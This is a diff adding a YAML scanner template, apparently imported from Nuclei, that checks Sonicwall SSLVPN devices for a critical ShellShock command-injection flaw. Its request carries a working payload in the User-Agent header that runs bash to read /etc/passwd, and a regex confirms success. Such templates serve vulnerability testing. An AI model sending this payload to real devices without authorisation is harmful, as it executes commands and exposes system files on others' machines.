@@ -1,0 +1,41 @@
+id: sonicwall-sslvpn-shellshock
+name: Sonicwall SSLVPN - Remote Code Execution (ShellShock)
+author: PR3R00T
+severity: critical
+description: Sonicwall SSLVPN contains a 'ShellShock' vulnerability which allows remote unauthenticated attackers to execute arbitrary commands.
+tags:
+- shellshock
+- sonicwall
+- rce
+- vpn
+- vuln
+- nuclei
+references:
+- https://twitter.com/chybeta/status/1353974652540882944
+- https://darrenmartyn.ie/2021/01/24/visualdoor-sonicwall-ssl-vpn-exploit/
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /cgi-bin/jarrewrite.sh HTTP/1.1
+
+    Host: {{Host}}
+
+    User-Agent: "() { :; }; echo ; /bin/bash -c ''cat /etc/passwd''"
+
+    Accept: */*
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
